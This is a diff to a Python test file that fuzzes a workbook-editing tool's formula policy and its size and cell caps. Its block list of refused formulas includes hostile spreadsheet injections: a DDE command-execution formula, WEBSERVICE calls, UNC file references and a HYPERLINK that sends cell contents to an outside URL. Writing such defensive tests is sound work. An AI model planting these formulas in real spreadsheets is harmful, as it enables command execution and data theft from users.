@@ -290,7 +290,16 @@ def test_fuzz_parse_range():
 _REFUSED = ['WEBSERVICE("https://x")', "IMAGE(1)", "RTD(1,2)", "CALL(1)", "REGISTER.ID(1)",
             "EXEC(1)", "STOCKHISTORY(1)", "LET(x,1,x)", "LAMBDA(x,x)", "[1]S!A1",
             "'C:\\x\\[b.xlsx]S'!A1", "'C:\\x\\S'!A1", "'/tmp/b'!A1", "cmd|'/c calc'!A1",
-            "_xlfn.WEBSERVICE(1)"]
+            "_xlfn.WEBSERVICE(1)",
+            # A qualifier anywhere in an operand, and a function call's own qualifier.
+            "[1]!f(1)", "'C:\\x\\[b.xlsx]S'!foo(1)", "Sheet1!WEBSERVICE(1)",
+            "A!A1:'/x'!A1", "SUM(A1:'\\\\h\\s\\[a.xlsx]S'!B2)",
+            # HYPERLINK with a file or a computed target; ";" between arguments.
+            'HYPERLINK("\\\\h\\s","x")', 'HYPERLINK("https://e/?d="&A1,"x")',
+            "SUM(A1;A2)", "IF(1;2;3)"]
+# Whitespace other than a space or a line break, and invisible format characters: inside a
+# function's token they hid the function from the name check.
+_HIDDEN = ["\t", "\r", "\u00a0", "\u3000", "\u200b", "\ufeff", "\u2060", "\u2009"]
 
 
 def _case(rng, text: str) -> str:
@@ -313,6 +322,9 @@ def test_fuzz_formula_policy():
         construct = rng.choice(_REFUSED)
         if not construct.startswith(("'", "[")):
             construct = _case(rng, construct)
+        if rng.random() < 0.3:
+            # A hidden character before the construct, or alone in place of it.
+            construct = rng.choice(_HIDDEN) + (construct if rng.random() < 0.5 else "1")
         inside = rng.random() < 0.4
         piece = '"' + construct.replace('"', '""') + '"' if inside else construct
         space = rng.choice(["", " ", "  "])
@@ -366,7 +378,8 @@ def _operation(rng):
     op = rng.choice(list(workbook_edit._OPS))
     required, optional = workbook_edit._OPS[op]
     out = {"op": op}
-    for key in list(required) + rng.sample(sorted(optional), k=min(2, len(optional))):
+    # Sorted: a set's order differs between processes, and the seed must give one input.
+    for key in sorted(required) + rng.sample(sorted(optional), k=min(2, len(optional))):
         pick = rng.random()
         if pick < 0.3:
             # Every field gets every wrong type in turn: a number for a list, a list for a
@@ -409,4 +422,54 @@ def test_fuzz_check_operations():
             continue
         if not (isinstance(operations, list) and 0 < len(operations) <= 200):
             bad.append(("passed", repr(operations)[:200]))
+            continue
+        size, cells = _caps_of(operations)
+        if size > workbook_edit.MAX_OPERATIONS_BYTES or cells > workbook_edit.MAX_CELLS_PER_EDIT:
+            bad.append(("over a cap", size, cells))
     assert bad == [], bad[:5]
+
+
+def _caps_of(operations) -> tuple:
+    """The JSON size and the cells of explicit ranges, counted here: the values written and
+    the cells of a styled format range (openpyxl reads the well-formed ranges the same way,
+    which the parse_range fuzz holds)."""
+    import json
+    from openpyxl.utils.cell import range_boundaries
+    size = len(json.dumps(operations, ensure_ascii=False).encode("utf-8"))
+    cells = 0
+    for op in operations:
+        if op.get("op") == "set_values":
+            rows = op["values"] if any(isinstance(r, list) for r in op["values"]) \
+                else [op["values"]]
+            cells += sum(1 for row in rows for value in row if value is not None)
+        elif op.get("op") == "format" and set(op) - {"op", "range", "sheet", "column_width",
+                                                     "row_height", "merge"}:
+            text = op["range"].replace("$", "")
+            if ":" in text and (text.split(":")[0].isalpha() or text.split(":")[0].isdigit()):
+                continue
+            c1, r1, c2, r2 = range_boundaries(text)
+            cells += (abs(c2 - c1) + 1) * (abs(r2 - r1) + 1)
+    return size, cells
+
+
+@pytest.mark.parametrize("operations, accepted", [
+    ([{"op": "format", "range": "A1:J10000", "bold": True}], True),
+    ([{"op": "format", "range": "A1:J10001", "bold": True}], False),
+    ([{"op": "format", "range": "A1:J5000", "bold": True},
+      {"op": "set_values", "start": "A1", "values": [[1] * 10] * 5000}], True),
+    ([{"op": "format", "range": "A1:J5000", "bold": True},
+      {"op": "set_values", "start": "A1", "values": [[1] * 10] * 5000 + [[1]]}], False),
+    ([{"op": "set_values", "start": "A1", "values": [["x" * 30_000] * 70] * 2}], False),
+    ([{"op": "set_values", "start": "A1", "values": [["x" * 30_000] * 66] * 2}], True),
+])
+def test_the_caps_on_both_sides(operations, accepted):
+    """Valid-shaped lists on both sides of the cell cap and the 4 MB cap."""
+    size, cells = _caps_of(operations)
+    within = size <= workbook_edit.MAX_OPERATIONS_BYTES and \
+        cells <= workbook_edit.MAX_CELLS_PER_EDIT
+    assert within == accepted
+    if accepted:
+        check_operations(operations)
+    else:
+        with pytest.raises(WorkbookOperationError):
+            check_operations(operations)
